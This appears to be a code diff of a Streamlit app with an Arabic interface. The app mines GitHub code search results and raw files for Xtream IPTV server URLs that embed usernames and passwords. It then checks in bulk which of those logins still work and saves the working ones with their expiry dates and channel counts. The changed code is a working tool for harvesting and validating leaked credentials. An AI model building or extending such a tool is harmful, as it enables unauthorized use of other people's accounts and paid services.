+                           sort_indexed=new_first, fast=fast2, open_files=open_files2,
+                           workers=workers, check_timeout=int(chk_to))
             else:
                 st.warning("⚠️ اختر كلمة على الأقل")
 
-    # ===== TAB 3: استخراج من نص =====
+    # ---------- TAB 3 ----------
     with tab3:
         st.subheader("🎯 استخراج سيرفرات من نص")
         text = st.text_area("الصق النص", height=250,
-            placeholder="http://server:8080/get.php?username=USER&password=PASS")
+                            placeholder="http://server:8080/get.php?username=USER&password=PASS")
         if st.button("🔎 استخراج", use_container_width=True, key="btn_extract"):
             servers = extract_xtream(text)
+            m3u = extract_m3u_links(text)
             if servers:
-                st.success(f"✅ {len(servers)} سيرفر")
+                st.success("✅ " + str(len(servers)) + " سيرفر")
                 st.code("\n".join(servers), language="text")
                 st.download_button("📥 تحميل", "\n".join(servers),
-                    file_name="xtream.txt", mime="text/plain")
+                                   file_name="xtream.txt", mime="text/plain")
             else:
                 st.warning("⚠️ لا يوجد")
+            if m3u:
+                st.info("🎬 قوائم m3u/m3u8: " + str(len(m3u)))
+                st.code("\n".join(m3u), language="text")
 
-    # ===== TAB 4: محفوظات =====
+    # ---------- TAB 4 ----------
     with tab4:
         st.subheader("💾 المحفوظات")
         data = load_data()
-        if not data:
+        servers_map = data.get("servers", {})
+        raw_map = data.get("raw", {})
+        if not servers_map and not raw_map:
             st.info("📭 فاضي")
         else:
-            st.write(f"**{len(data)} نتيجة**")
-            for k, v in data.items():
-                with st.expander(f"✅ {v.get('url','?')} — {v.get('channels',0)} قناة"):
-                    st.json(v)
+            alive = {k: v for k, v in servers_map.items() if v.get("alive")}
+            st.write("**" + str(len(servers_map)) + "** نتيجة · **" + str(len(alive)) +
+                     "** شغّال · **" + str(len(raw_map)) + "** تم استخراجها (غير مفحوصة)")
+
+            if servers_map:
+                rows = []
+                for k, v in servers_map.items():
+                    rows.append({
+                        "url": v.get("url", ""), "user": v.get("user") or "",
+                        "pass": v.get("pass") or "", "status": v.get("status", ""),
+                        "channels": v.get("channels", 0), "movies": v.get("movies", 0),
+                        "series": v.get("series", 0), "exp": v.get("exp_read") or "",
+                        "tz": v.get("tz") or "", "checked": v.get("checked_at") or "",
+                    })
+                try:
+                    import pandas as pd
+                    df = pd.DataFrame(rows)
+                    st.dataframe(df, use_container_width=True)
+                except Exception:
+                    for k, v in servers_map.items():
+                        with st.expander(str(v.get("status", "")) + " " + str(v.get("url", "?")) +
+                                         " — " + str(v.get("channels", 0)) + " قناة"):
+                            st.json(v)
+
+            entries_txt = "\n".join(sorted(raw_map.keys()))
+            c1, c2, c3 = st.columns(3)
+            with c1:
+                st.download_button("📥 TXT (كل السيرفرات)", entries_txt,
+                                   file_name="xtream_all.txt", mime="text/plain")
+            with c2:
+                st.download_button("📥 JSON", json.dumps(data, ensure_ascii=False, indent=2),
+                                   file_name="export.json", mime="application/json")
+            with c3:
+                alive_entries = "\n".join(sorted(
+                    v.get("entry", "") for v in servers_map.values() if v.get("alive")))
+                st.download_button("📥 TXT (شغّال بس)", alive_entries,
+                                   file_name="xtream_alive.txt", mime="text/plain")
+
             c1, c2 = st.columns(2)
             with c1:
-                st.download_button("📥 تصدير JSON",
-                    json.dumps(data, ensure_ascii=False, indent=2),
-                    file_name="export.json", mime="application/json")
+                if st.button("🔬 إعادة فحص المحفوظات", use_container_width=True):
+                    run_check(saved_only=True, workers=workers,
+                              check_timeout=int(chk_to), fast=fast_mode)
             with c2:
-                if st.button("🗑️ حذف الكل"):
-                    save_data({}); st.rerun()
+                if st.button("🗑️ حذف الكل", use_container_width=True):
+                    save_data({"_v": 2, "servers": {}, "raw": {}, "meta": {}})
+                    st.rerun()
 
-# ========== دالة البحث الرئيسية ==========
-def run_search(queries, pages, per_page, auto_check, max_check):
-    token = st.session_state.get("gh_token", "") or None
-    all_items = []
-    seen_urls = set()
 
-    prog = st.progress(0)
-    stat = st.empty()
-
-    total_tasks = len(queries) * pages
-    done = 0
-
-    for q in queries:
-        for p in range(1, pages + 1):
-            stat.text(f"🔎 '{q[:40]}' صفحة {p}...")
-            items, err = search_code(q, token=token, per_page=per_page, page=p)
-            done += 1
-            prog.progress(done / total_tasks)
-
-            if err:
-                st.warning(f"⚠️ {q[:30]}: {err}")
-                if "Rate Limit" in str(err):
-                    st.error("🚫 تجاوزت الحد — استنى شوية أو ضيف توكن")
-                    break
-            elif items:
-                for it in items:
-                    key = f"{it['repository']['full_name']}/{it['path']}"
-                    if key not in seen_urls:
-                        seen_urls.add(key)
-                        all_items.append(it)
-            # rate limit بدون توكن
-            if not token and p < pages:
-                time.sleep(7)
-
-    prog.empty(); stat.empty()
-
-    if not all_items:
-        st.warning("⚠️ لا نتائج")
+# ==================== محرك البحث ====================
+def run_search(queries, pages, per_page, auto_check, max_check,
+               sort_indexed=True, fast=False, open_files=250,
+               workers=MAX_WORKERS, check_timeout=CHECK_TIMEOUT):
+    token = (st.session_state.get("gh_token") or "").strip()
+    if not token:
+        st.error("🔑 لازم توكن GitHub — Code Search يرجّع 401 بدون توكن.")
         return
 
-    st.success(f"✅ {len(all_items)} ملف — جاري تحليلهم...")
+    queries = list(dict.fromkeys([q.strip() for q in queries if q.strip()]))
+    pages = max(1, min(int(pages), CODE_SEARCH_MAX_PAGE))
+    tasks = [(q, p) for q in queries for p in range(1, pages + 1)]
 
-    # جلب الملفات بشكل متوازي
-    all_servers = set()
-    prog = st.progress(0)
+    gate = SearchGate(SEARCH_PER_MIN)
+    prog = st.progress(0.0)
     stat = st.empty()
+    t0 = time.time()
 
-    def fetch_one(it):
-        return fetch_file(it["repository"]["full_name"], it["path"], token)
+    st.info("🔎 " + str(len(queries)) + " كلمة × " + str(pages) + " صفحة = " +
+            str(len(tasks)) + " طلب (حد GitHub 10/دقيقة) · الترتيب: " +
+            ("الأحدث (indexed)" if sort_indexed else "أفضل تطابق"))
 
-    with ThreadPoolExecutor(max_workers=MAX_WORKERS) as ex:
-        futs = {ex.submit(fetch_one, it): it for it in all_items}
-        d = 0
+    items = {}
+    errors = []
+
+    def work(t):
+        q, p = t
+        return q, p, search_code(q, token, per_page, p, sort_indexed, gate)
+
+    with ThreadPoolExecutor(max_workers=min(16, max(1, len(tasks)))) as ex:
+        futs = [ex.submit(work, t) for t in tasks]
+        done = 0
         for fut in as_completed(futs):
+            done += 1
             try:
-                content = fut.result()
-                if content:
-                    all_servers.update(extract_xtream(content))
-            except Exception:
-                pass
-            d += 1
-            prog.progress(d / len(all_items))
-            stat.text(f"⏳ تحليل {d}/{len(all_items)}")
+                q, p, out = fut.result()
+                its, err = out
+            except Exception as e:
+                its, err = None, str(e)[:100]
+            if err:
+                errors.append((q, p, err))
+            elif its:
+                for it in its:
+                    key = str(it["repository"]["full_name"]) + "::" + str(it.get("path"))
+                    if key not in items:
+                        items[key] = it
+            el = time.time() - t0
+            prog.progress(min(done / len(tasks), 1.0))
+            eta = (el / done) * (len(tasks) - done)
+            stat.text("🔎 " + str(done) + "/" + str(len(tasks)) + " طلب · " +
+                      str(len(items)) + " ملف · " + str(int(el)) + "s · ETA " +
+                      str(int(eta)) + "s")
 
-    prog.empty(); stat.empty()
+    prog.empty()
+    stat.empty()
 
-    servers = sorted(all_servers)
-    st.info(f"🎯 {len(servers)} سيرفر/رابط")
+    if errors:
+        seen_err = {}
+        for q, p, e in errors:
+            seen_err.setdefault(e, []).append(q)
+        for e, qs in seen_err.items():
+            st.warning("⚠️ " + str(e) + " (" + str(len(qs)) + " طلب)")
+
+    if not items:
+        st.warning("⚠️ لا نتائج — تأكد من التوكن ومن صيغة الكويري.")
+        return
+
+    st.success("✅ " + str(len(items)) + " ملف · تحليل...")
+
+    # ---------- استخراج فوري من نتائج البحث (بدون أي تحميل) ----------
+    servers = set()
+    m3us = set()
+    hit_items = set()
+    for key, it in items.items():
+        found = False
+        for tm in it.get("text_matches") or []:
+            frag = tm.get("fragment") or ""
+            if not frag:
+                continue
+            s = extract_xtream(frag)
+            servers.update(s)
+            m3us.update(extract_m3u_links(frag))
+            if s:
+                found = True
+        if found:
+            hit_items.add(key)
+
+    st.info("🎯 " + str(len(servers)) + " سيرفر من نتائج البحث (بدون تحميل ملفات)")
+
+    # ---------- تحميل الملفات الناقصة من raw.githubusercontent ----------
+    todo = [it for k, it in items.items() if k not in hit_items]
+    if open_files > 0 and todo:
+        todo = todo[:open_files]
+        prog = st.progress(0.0)
+        stat = st.empty()
+        dl_ok = 0
+
+        def grab(it):
+            return it, fetch_raw(it)
+
+        with ThreadPoolExecutor(max_workers=max(4, int(workers))) as ex:
+            futs = [ex.submit(grab, it) for it in todo]
+            d = 0
+            for fut in as_completed(futs):
+                d += 1
+                try:
+                    it, content = fut.result()
+                    if content:
+                        dl_ok += 1
+                        servers.update(extract_xtream(content))
+                        m3us.update(extract_m3u_links(content))
+                except Exception:
+                    pass
+                prog.progress(d / len(todo))
+                stat.text("📥 تحميل " + str(d) + "/" + str(len(todo)) + " · ✅ " + str(dl_ok))
+        prog.empty()
+        stat.empty()
+        st.info("📥 تم فتح " + str(dl_ok) + "/" + str(len(todo)) + " ملف · الإجمالي " +
+                str(len(servers)) + " سيرفر")
+    elif todo:
+        st.caption("⏭️ تخطّينا فتح " + str(len(todo)) + " ملف (0 = استخراج من نتائج البحث فقط)")
+
+    servers = sorted(servers)
     st.session_state["last_servers"] = servers
 
     if servers:
-        with st.expander("👁️ عرض الكل"):
-            st.code("\n".join(servers), language="text")
-        st.download_button("📥 تحميل TXT", "\n".join(servers),
-            file_name=f"xtream_{int(time.time())}.txt", mime="text/plain")
+        c1, c2 = st.columns([1, 1])
+        with c1:
+            st.download_button("📥 تحميل TXT", "\n".join(servers),
+                               file_name="xtream_" + str(int(time.time())) + ".txt",
+                               mime="text/plain", key="dl_servers")
+        with c2:
+            with st.expander("👁️ عرض الكل (" + str(len(servers)) + ")"):
+                st.code("\n".join(servers[:2000]), language="text")
 
-    # فحص
+    # ---------- حفظ كل السيرفرات (تراكم => سيرفرات أكتر) ----------
+    data = load_data()
+    raw_map = data.setdefault("raw", {})
+    added = 0
+    for s in servers:
+        k = hashlib.sha1(s.encode()).hexdigest()[:12]
+        if k not in raw_map:
+            raw_map[k] = s
+            added += 1
+    data.setdefault("meta", {})["last_search"] = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    data["meta"]["last_count"] = len(servers)
+    save_data(data)
+    st.caption("💾 تراكم: " + str(added) + " جديد · الإجمالي " + str(len(raw_map)) + " في المكتبة")
+
+    # ---------- الفحص ----------
     if auto_check and servers:
         st.divider()
         st.markdown("### 🔬 فحص السيرفرات")
-        to_check = servers[:max_check]
-        prog = st.progress(0); stat = st.empty()
-        results = []
+        run_check(entries=servers, workers=workers, check_timeout=check_timeout,
+                  fast=fast, limit=max_check)
 
-        with ThreadPoolExecutor(max_workers=MAX_WORKERS) as ex:
-            futs = {ex.submit(check_xtream, s): s for s in to_check}
-            d = 0
-            for fut in as_completed(futs):
-                try:
-                    results.append(fut.result())
-                except Exception as e:
-                    results.append({"entry": futs[fut], "status": "❌", "err": str(e)[:80]})
-                d += 1
-                prog.progress(d / len(to_check))
-                stat.text(f"⏳ {d}/{len(to_check)}")
-        prog.empty(); stat.empty()
 
-        ok = sum(1 for r in results if "✅" in r.get("status", ""))
-        c1, c2, c3 = st.columns(3)
-        c1.metric("✅ يعمل", ok)
-        c2.metric("❌ فاشل", len(results) - ok)
-        c3.metric("📊 الإجمالي", len(results))
+def run_check(entries=None, saved_only=False, workers=MAX_WORKERS,
+              check_timeout=CHECK_TIMEOUT, fast=False, limit=None):
+    data = load_data()
+    if not entries:
+        entries = sorted(data.get("raw", {}).values())
+    if not entries:
+        st.info("📭 لا توجد سيرفرات لفحصها")
+        return
+    if limit:
+        entries = entries[:limit]
 
-        # عرض
-        for r in results:
-            if "✅" in r.get("status", ""):
-                with st.expander(f"✅ {r['url']} — {r.get('channels',0)} قناة"):
-                    st.write(f"👤 `{r.get('user')}` | 🔑 `{r.get('pass')}`")
-                    st.write(f"📅 Exp: `{r.get('exp_read','N/A')}` | 🔗 Conn: `{r.get('active')}/{r.get('max_conn')}`")
-                    st.write(f"🌍 `{r.get('tz','N/A')}`")
-                    st.write(f"📺 {r.get('channels',0)} | 🎬 {r.get('movies',0)} | 📼 {r.get('series',0)}")
+    prog = st.progress(0.0)
+    stat = st.empty()
+    t0 = time.time()
+    results = []
 
-        # حفظ
-        data = load_data()
-        for r in results:
-            if "✅" in r.get("status", ""):
-                key = hashlib.md5(r["entry"].encode()).hexdigest()[:12]
-                data[key] = r
-        save_data(data)
-        st.success("💾 تم الحفظ")
+    def job(e):
+        return check_xtream(e, timeout=check_timeout, fast=fast)
 
-# ========== نقطة البداية ==========
+    with ThreadPoolExecutor(max_workers=max(4, int(workers))) as ex:
+        futs = [ex.submit(job, e) for e in entries]
+        d = 0
+        for fut in as_completed(futs):
+            d += 1
+            try:
+                results.append(fut.result())
+            except Exception as e:
+                results.append({"entry": "?", "status": "❌", "err": str(e)[:80], "alive": False})
+            el = time.time() - t0
+            prog.progress(d / len(entries))
+            stat.text("⏳ " + str(d) + "/" + str(len(entries)) + " · " + str(int(el)) + "s")
+    prog.empty()
+    stat.empty()
+
+    results.sort(key=lambda r: (not r.get("alive"), -int(r.get("channels") or 0)))
+    ok = sum(1 for r in results if r.get("alive"))
+    c1, c2, c3 = st.columns(3)
+    c1.metric("✅ يعمل", ok)
+    c2.metric("❌ فاشل", len(results) - ok)
+    c3.metric("📊 الإجمالي", len(results))
+
+    for r in results:
+        if r.get("alive"):
+            with st.expander(str(r.get("status", "")) + " " + str(r.get("url", "?")) +
+                             " — " + str(r.get("channels", 0)) + " قناة"):
+                st.write("👤 " + str(r.get("user")) + " | 🔑 " + str(r.get("pass")))
+                st.write("📅 Exp: " + str(r.get("exp_read", "N/A")) + " | 🔗 Conn: " +
+                         str(r.get("active")) + "/" + str(r.get("max_conn")))
+                st.write("🌍 " + str(r.get("tz", "N/A")))
+                st.write("📺 " + str(r.get("channels", 0)) + " | 🎬 " +
+                         str(r.get("movies", 0)) + " | 📼 " + str(r.get("series", 0)))
+
+    data = load_data()
+    smap = data.setdefault("servers", {})
+    for r in results:
+        if not r.get("entry"):
+            continue
+        k = hashlib.sha1(r["entry"].encode()).hexdigest()[:12]
+        smap[k] = r
+    data.setdefault("meta", {})["last_check"] = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    save_data(data)
+    st.success("💾 تم الحفظ")
+
+
+# ==================== نقطة البداية ====================
 def main():
     if "logged_in" not in st.session_state:
         st.session_state.logged_in = False
@@ -487,6 +1048,7 @@ def main():
         login_screen()
     else:
         main_app()
+
 
 if __name__ == "__main__":
     main()
